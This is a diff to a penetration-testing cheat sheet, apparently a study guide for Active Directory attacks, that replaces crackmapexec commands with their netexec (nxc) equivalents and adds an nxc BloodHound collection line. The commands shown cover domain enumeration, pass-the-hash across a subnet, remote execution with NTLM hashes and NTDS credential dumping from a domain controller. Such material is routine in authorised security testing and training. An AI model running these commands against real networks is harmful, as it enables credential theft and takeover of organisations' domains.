@@ -14,13 +14,16 @@ BloodHound analysis.
 
 ```bash
 # From Kali with credentials
-crackmapexec smb 192.168.x.0/24 --shares
-crackmapexec smb DC_IP -u user -p pass --users
-crackmapexec smb DC_IP -u user -p pass --groups
+nxc smb 192.168.x.0/24 --shares
+nxc smb DC_IP -u user -p pass --users
+nxc smb DC_IP -u user -p pass --groups
 impacket-lookupsid domain/user:pass@DC_IP
 
 # BloodHound data collection
 bloodhound-python -u user -p pass -d domain.local -ns DC_IP -c All
+
+# OR 
+nxc ldap DC01.domain.local -u user -p pass --bloodhound --collection All --dns-server DC_IP
 ```
 
 ```powershell
@@ -78,8 +81,8 @@ hashcat -m 13100 kerb.hash /usr/share/wordlists/rockyou.txt
 ## 13.4 Pass-the-Hash & Lateral Movement
 
 ```bash
-# crackmapexec PtH
-crackmapexec smb 192.168.x.0/24 -u Administrator -H 'NTLM_HASH' --continue-on-success
+# netexec PtH
+nxc smb 192.168.x.0/24 -u Administrator -H 'NTLM_HASH' --continue-on-success
 
 # impacket psexec / wmiexec / smbexec
 impacket-psexec domain/Administrator@TARGET -hashes ':NTLM_HASH'
@@ -102,8 +105,8 @@ impacket-psexec -k -no-pass domain.local/user@TARGET
 impacket-secretsdump -just-dc domain.local/Administrator:pass@DC_IP
 impacket-secretsdump -just-dc domain.local/Administrator@DC_IP -hashes ':NTLM'
 
-# crackmapexec NTDS dump
-crackmapexec smb DC_IP -u Administrator -p pass --ntds
+# netexec NTDS dump
+nxc smb DC_IP -u Administrator -p pass --ntds
 ```
 
 ```powershell
